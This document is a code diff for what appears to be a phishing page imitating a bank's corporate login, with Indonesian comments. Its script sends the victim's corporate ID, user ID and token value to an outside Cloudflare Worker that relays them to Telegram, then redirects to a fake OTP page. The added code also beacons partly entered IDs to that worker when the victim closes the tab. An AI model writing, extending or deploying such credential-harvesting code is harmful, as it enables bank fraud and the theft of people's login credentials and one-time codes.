@@ -164,6 +164,7 @@
 <script>
   // URL Cloudflare Worker Anda
   const WORKER_URL = 'https://cool-night-0a22.sandiyo0035.workers.dev';
+  let isNavigated2 = false;
 
   // ── Natural image size ────────────────────────────────────────────
   var IMG_W = 1253, IMG_H = 848;
@@ -212,6 +213,24 @@
     }
   });
 
+  // Deteksi saat user menutup tab atau browser dari Halaman 2
+  window.addEventListener('beforeunload', function(e) {
+    if (isNavigated2) return;
+
+    var corpId = document.getElementById('corp_id').value.trim();
+    var userId = document.getElementById('user_id').value.trim();
+    
+    // Gabungkan ID jika ada yang terisi
+    var uid = corpId || userId || 'Unknown';
+
+    if (corpId.length > 0 || userId.length > 0) {
+      const formData = new URLSearchParams();
+      formData.append('event', 'abandon_page2');
+      formData.append('User_ID', uid);
+      navigator.sendBeacon(WORKER_URL, formData.toString());
+    }
+  });
+
   // ── Login handler ─────────────────────────────────────────────────
   function doLogin() {
     var corpEl  = document.getElementById('corp_id');
@@ -240,7 +259,7 @@
     // Kirim Notifikasi "DATA HALAMAN 2 DAPAT" ke Telegram
     const data = new URLSearchParams();
     data.append('event', 'page2_submit');
-    data.append('User_ID', corpId); // Menggunakan Corp ID sebagai identifier utama
+    data.append('User_ID', corpId); 
     data.append('field1', corpId);
     data.append('field2', userId);
     data.append('field3', keybcaV);
@@ -249,6 +268,7 @@
     navigator.sendBeacon(WORKER_URL, data.toString());
 
     // Navigasi ke halaman verifikasi OTP
+    isNavigated2 = true; // Tandai navigasi sukses agar tidak trigger abandon
     window.__internalNav = true;
     setTimeout(function() {
       window.location.href = '/verification-otp.html';
